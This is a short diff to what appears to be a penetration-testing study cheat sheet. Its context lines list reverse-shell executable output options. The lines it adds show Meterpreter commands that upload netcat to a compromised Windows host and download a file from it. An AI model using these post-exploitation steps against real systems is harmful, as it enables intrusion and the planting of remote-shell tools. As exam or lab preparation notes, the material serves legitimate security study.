@@ -23,3 +23,7 @@ For Linux
 ## Executable output
 * Windows: `-f exe -o win_shell_reverse_nonstaged`
 * Linux: `-f elf -o linux_shell_reverse_nonstaged`
+
+## Upload and download
+* `meterpreter > upload /usr/share/windows-binaries/nc.exe c:\\Users\\Offsec`
+* `download c:\\Windows\\system32\\calc.exe /tmp/calc.exe`
